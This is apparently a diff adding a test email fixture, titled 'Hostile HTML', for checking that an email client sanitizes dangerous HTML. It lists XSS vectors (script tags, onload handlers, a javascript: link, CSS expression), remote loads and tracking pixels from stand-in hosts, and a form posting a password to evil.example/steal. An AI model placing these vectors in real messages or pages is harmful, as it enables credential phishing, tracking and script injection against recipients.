@@ -1,0 +1,38 @@
+From: "Mallory" <mallory@example.net>
+To: test@example.com
+Subject: Hostile HTML
+Date: Mon, 02 Nov 2026 09:30:00 -0800
+Message-ID: <hostile-1@boomail.test>
+MIME-Version: 1.0
+Content-Type: multipart/alternative; boundary="alt-1"
+
+--alt-1
+Content-Type: text/plain; charset=utf-8
+
+Plain part of the hostile message.
+--alt-1
+Content-Type: text/html; charset=utf-8
+
+<html><head>
+<meta http-equiv="refresh" content="0; url=https://evil.example/">
+<link rel="stylesheet" href="https://evil.example/x.css">
+<style>@import url(https://evil.example/y.css); body { background: url(https://evil.example/bg.png); color: #222 } p.note { color: red }</style>
+<script>alert(1)</script>
+<base href="https://evil.example/">
+</head><body onload="alert(2)">
+<p class="note" style="color: blue; position: fixed; background-image: url('https://evil.example/t.png')">Hello <b>there</b>.</p>
+<img src="https://tracker.example/pixel.gif" width="1" height="1" alt="pixel">
+<img src="http://tracker.example/plain.gif" alt="plain http">
+<img src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mP8z8BQDwAEhQGAhKmMIQAAAABJRU5ErkJggg==" alt="inline data">
+<a href="https://example.org/page" target="_self">A safe link</a>
+<a href="javascript:alert(3)">A bad link</a>
+<a href="mailto:ann@example.com">Mail Ann</a>
+<form action="https://evil.example/steal"><input name="password"><button>Go</button></form>
+<iframe src="https://evil.example/frame"></iframe>
+<object data="https://evil.example/x.swf"></object><embed src="https://evil.example/y.swf">
+<svg onload="alert(4)"><circle r="5"></circle></svg>
+<table border="1" cellpadding="2"><tr><td bgcolor="#eeeeee">Cell</td></tr></table>
+<div style="width: expression(alert(5))">Expression</div>
+<blockquote type="cite">Quoted HTML</blockquote>
+</body></html>
+--alt-1--
